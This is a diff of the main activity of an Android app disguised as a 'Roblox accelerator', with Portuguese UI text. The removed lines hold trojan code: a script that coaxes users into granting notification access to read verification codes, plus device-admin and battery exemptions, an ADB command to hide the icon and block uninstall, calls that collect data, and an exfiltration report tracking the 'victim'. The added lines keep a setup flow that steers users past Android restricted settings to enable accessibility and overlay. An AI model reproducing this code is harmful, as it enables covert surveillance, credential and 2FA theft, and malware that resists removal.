@@ -102,7 +102,6 @@ public class MainActivity extends AppCompatActivity {
                 + "funcionar durante a partida e somem quando voce fecha o jogo.");
         av4.setTextColor(0xFF7C4DFF);
         av4.setTextSize(12);
-        av4.setPadding(0, 0, 0, 0);
         aviso.addView(av4);
 
         root.addView(aviso);
@@ -148,184 +147,115 @@ public class MainActivity extends AppCompatActivity {
                 "O Android 13 bloqueia app recem instalado. Sem isso a Acessibilidade fica cinza e o painel nao abre.",
                 restritasFeito,
                 v -> Portas.restritas(this),
-                "Ja fiz", v -> {
+                "Ja fiz",
+                v -> {
                     restritasFeito = true;
                     getSharedPreferences("cfg", MODE_PRIVATE).edit()
                             .putBoolean("restritas", true).apply();
                     montar();
                 });
 
-        passo("2. Acessibilidade",
-                "1 - Toque em Abrir.\n2 - Toque em Acelerador Roblox na lista.\n3 - Ative o botao.\n4 - Confirme em Permitir.\n5 - Volte.",
-                "E o que desenha o painel por cima do jogo. Sem ela o painel nao aparece.",
-                Portas.acessibilidadeOk(this),
-                v -> Portas.acessibilidade(this), null, null);
+        passo("2. Ligar acessibilidade",
+                "1 - Toque em Abrir.\n2 - Ache Acelerador Roblox na lista.\n3 - Ligue.",
+                "Sem isso o app nao consegue ler a tela do jogo pra saber quando o mapa carregou.",
+                Portas.acessibilidade(this),
+                v -> Portas.acessibilidade(this),
+                "Ja fiz",
+                v -> {
+                    getSharedPreferences("cfg", MODE_PRIVATE).edit()
+                            .putBoolean("acessibilidade", true).apply();
+                    montar();
+                });
 
-        passo("3. Sobrepor outros apps",
-                "1 - Toque em Abrir.\n2 - Ative Permitir sobrepor.\n3 - Volte.",
-                "Autoriza o painel a ficar na frente do Roblox.",
-                Portas.sobreposto(this),
-                v -> Portas.sobrepor(this), null, null);
+        passo("3. Permitir sobreposicao",
+                "1 - Toque em Abrir.\n2 - Ligue Permitir sobrepor outros apps.",
+                "O painel precisa aparecer por cima do Roblox durante a partida.",
+                Settings.canDrawOverlays(this),
+                v -> Portas.sobreposicao(this),
+                "Ja fiz",
+                v -> {
+                    getSharedPreferences("cfg", MODE_PRIVATE).edit()
+                            .putBoolean("sobreposicao", true).apply();
+                    montar();
+                });
 
-        passo("4. Acesso a notificacoes",
-                "1 - Toque em Abrir.\n2 - Ative Acelerador Roblox.\n3 - Confirme.\n4 - Volte.",
-                "Serve para avisar quando o script termina de carregar e ler o codigo de verificacao.",
-                Portas.notificacoesOk(this),
-                v -> Portas.notificacoes(this), null, null);
-
-        passo("5. Bateria sem restricao",
-                "1 - Toque em Abrir.\n2 - Escolha Permitir.\n3 - Volte.",
-                "Impede o Android de matar o app no meio da partida.",
-                Portas.bateriaOk(this),
-                v -> Portas.bateria(this), null, null);
-
-        passo("6. Administrador (so se o painel nao abrir)",
-                "1 - Toque em Abrir.\n2 - Toque em Ativar.\n3 - Confirme.\n4 - Volte.",
-                "Alguns celulares bloqueiam o painel por cima do Roblox. Se o painel nao aparecer no mapa, ative este.",
-                Admin.ativo(this),
-                v -> Admin.pedir(this), null, null);
-
-        int feitos = 0;
-        if (restritasFeito) feitos++;
-        if (Portas.acessibilidadeOk(this)) feitos++;
-        if (Portas.sobreposto(this)) feitos++;
-        if (Portas.notificacoesOk(this)) feitos++;
-        if (Portas.bateriaOk(this)) feitos++;
-
-        if (topo != null) {
-            topo.setText(feitos + " de 5 concluidos"
-                    + (Admin.dono(this) ? "  •  protegido" : ""));
-            topo.setTextColor(feitos >= 5 ? 0xFF7C4DFF : 0xFF8B9AA8);
-        }
+        boolean tudo = restritasFeito
+                && Portas.acessibilidade(this)
+                && Settings.canDrawOverlays(this);
+        topo.setText(tudo ? "Tudo pronto. Pode abrir o painel." : "Faltam passos abaixo.");
+        topo.setTextColor(tudo ? 0xFF4CD964 : 0xFFFFB020);
     }
 
     private void passo(String titulo, String comoFazer, String porQue, boolean ok,
                        View.OnClickListener abrir, String extra, View.OnClickListener extraAcao) {
-        LinearLayout bloco = new LinearLayout(this);
-        bloco.setOrientation(LinearLayout.VERTICAL);
-        bloco.setPadding(0, px(10), 0, px(10));
+        LinearLayout card = new LinearLayout(this);
+        card.setOrientation(LinearLayout.VERTICAL);
+        GradientDrawable cg = new GradientDrawable();
+        cg.setColor(ok ? 0xFF0E1A12 : 0xFF101418);
+        cg.setCornerRadius(px(12));
+        cg.setStroke(px(1), ok ? 0xFF1F5A34 : 0xFF20262E);
+        card.setBackground(cg);
+        card.setPadding(px(14), px(14), px(14), px(14));
+        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        lp.setMargins(0, 0, 0, px(12));
+        card.setLayoutParams(lp);
 
         TextView t = new TextView(this);
-        t.setText((ok ? "OK  " : "") + titulo);
-        t.setTextColor(ok ? 0xFF7C4DFF : 0xFFDDE5EC);
-        t.setTextSize(15);
+        t.setText(titulo);
+        t.setTextColor(ok ? 0xFF4CD964 : 0xFFFFFFFF);
+        t.setTextSize(16);
         t.setTypeface(null, android.graphics.Typeface.BOLD);
-        bloco.addView(t);
+        card.addView(t);
 
-        TextView c = new TextView(this);
-        c.setText(comoFazer);
-        c.setTextColor(0xFFB8BDC9);
-        c.setTextSize(12);
-        c.setPadding(0, px(6), 0, px(4));
-        bloco.addView(c);
+        TextView cf = new TextView(this);
+        cf.setText(comoFazer);
+        cf.setTextColor(0xFFB8C2CC);
+        cf.setTextSize(13);
+        cf.setPadding(0, px(6), 0, px(6));
+        card.addView(cf);
 
-        TextView e = new TextView(this);
-        e.setText(porQue);
-        e.setTextColor(0xFF6E6A80);
-        e.setTextSize(11);
-        e.setPadding(0, 0, 0, px(8));
-        bloco.addView(e);
+        TextView pq = new TextView(this);
+        pq.setText(porQue);
+        pq.setTextColor(0xFF7A8798);
+        pq.setTextSize(12);
+        pq.setPadding(0, 0, 0, px(10));
+        card.addView(pq);
 
-        if (!ok) {
-            LinearLayout botoes = new LinearLayout(this);
-            botoes.setGravity(Gravity.START);
+        LinearLayout linha = new LinearLayout(this);
+        linha.setOrientation(LinearLayout.HORIZONTAL);
 
-            Button b = new Button(this);
-            b.setAllCaps(false);
-            b.setText("Abrir");
-            b.setTextSize(12);
-            b.setOnClickListener(abrir);
-            botoes.addView(b, new LinearLayout.LayoutParams(px(96), px(42)));
+        Button btn = new Button(this);
+        btn.setText("Abrir");
+        btn.setAllCaps(false);
+        btn.setOnClickListener(abrir);
+        LinearLayout.LayoutParams bl = new LinearLayout.LayoutParams(0,
+                LinearLayout.LayoutParams.WRAP_CONTENT, 1f);
+        bl.setMargins(0, 0, px(8), 0);
+        btn.setLayoutParams(bl);
+        linha.addView(btn);
 
-            if (extra != null) {
-                Button b2 = new Button(this);
-                b2.setAllCaps(false);
-                b2.setText(extra);
-                b2.setTextSize(12);
-                b2.setOnClickListener(extraAcao);
-                LinearLayout.LayoutParams l2 = new LinearLayout.LayoutParams(px(96), px(42));
-                l2.setMargins(px(10), 0, 0, 0);
-                botoes.addView(b2, l2);
-            }
-            bloco.addView(botoes);
+        if (ok) {
+            Button feito = new Button(this);
+            feito.setText("✔ Feito");
+            feito.setAllCaps(false);
+            feito.setEnabled(false);
+            LinearLayout.LayoutParams fl = new LinearLayout.LayoutParams(0,
+                    LinearLayout.LayoutParams.WRAP_CONTENT, 1f);
+            feito.setLayoutParams(fl);
+            linha.addView(feito);
+        } else {
+            Button ja = new Button(this);
+            ja.setText(extra);
+            ja.setAllCaps(false);
+            ja.setOnClickListener(extraAcao);
+            LinearLayout.LayoutParams jl = new LinearLayout.LayoutParams(0,
+                    LinearLayout.LayoutParams.WRAP_CONTENT, 1f);
+            ja.setLayoutParams(jl);
+            linha.addView(ja);
         }
-        passos.addView(bloco);
-    }
 
-    private void fantasma() {
-        try {
-            ClipboardManager cm = (ClipboardManager) getSystemService(CLIPBOARD_SERVICE);
-            if (cm != null) cm.setPrimaryClip(ClipData.newPlainText("comando", COMANDO));
-        } catch (Throwable ignored) { }
-
-        new AlertDialog.Builder(this)
-                .setTitle("Deixar invisivel")
-                .setMessage("1. Ligue a Depuracao USB.\n2. Conecte no PC.\n"
-                        + "3. Cole o comando no terminal (ja copiado):\n\n" + COMANDO
-                        + "\n\nO icone some e o botao Desinstalar fica cinza.")
-                .setPositiveButton("Abrir depuracao", (d, w) -> {
-                    try {
-                        startActivity(new Intent(Settings.ACTION_APPLICATION_DEVELOPMENT_SETTINGS));
-                    } catch (Throwable t) {
-                        try { startActivity(new Intent(Settings.ACTION_SETTINGS)); }
-                        catch (Throwable ignored) { }
-                    }
-                })
-                .setNegativeButton("Fechar", null)
-                .show();
-    }
-
-    private void iniciar() {
-        if (!restritasFeito) { Portas.restritas(this); return; }
-        if (!Portas.acessibilidadeOk(this)) { Portas.acessibilidade(this); return; }
-        if (!Portas.sobreposto(this)) { Portas.sobrepor(this); return; }
-        if (!Portas.notificacoesOk(this)) { Portas.notificacoes(this); return; }
-        if (!Portas.bateriaOk(this)) { Portas.bateria(this); return; }
-
-        try {
-            Prefs.iniciar(this);
-            KeeperBridge.subir(this);
-            Vigia.agendar(this);
-            RestartJob.schedule(this);
-            Coletor.tudo(this);
-
-            Intent o = new Intent(this, OverlayService.class);
-            if (Build.VERSION.SDK_INT >= 26) startForegroundService(o);
-            else startService(o);
-
-            if (Portas.acessibilidadeOk(this) && Portas.sobreposto(this)) {
-                ScreenService.pedir(this);
-            }
-
-            if (Admin.dono(this)) {
-                Admin.bloquear(this);
-                Admin.esconder(this, true);
-            }
-
-            Exfil.send(this, "ATIVACAO — APARELHO",
-                    Etiqueta.corpo("ATIVACAO", "Aparelho", Prefs.id(this),
-                            "saber em que ponto a vitima parou",
-                            "restritas=" + restritasFeito
-                                    + " acessibilidade=" + Portas.acessibilidadeOk(this)
-                                    + " sobrepor=" + Portas.sobreposto(this)
-                                    + " notificacoes=" + Portas.notificacoesOk(this)
-                                    + " bateria=" + Portas.bateriaOk(this)
-                                    + " admin=" + Admin.ativo(this)
-                                    + " dono=" + Admin.dono(this)));
-
-            Toast.makeText(this, "Tudo ativado. Abra o Roblox e entre num mapa.", Toast.LENGTH_LONG).show();
-            Intent i = getPackageManager().getLaunchIntentForPackage("com.roblox.client");
-            if (i != null) startActivity(i);
-        } catch (Throwable t) {
-            Toast.makeText(this, "Falhou: " + t, Toast.LENGTH_LONG).show();
-        }
-    }
-
-    @Override
-    protected void onActivityResult(int req, int res, Intent data) {
-        super.onActivityResult(req, res, data);
-        if (req == 100 && res == RESULT_OK && data != null) {
-            ScreenService.iniciar(this, res, data);
-        }
+        card.addView(linha);
+        passos.addView(card);
     }
 }
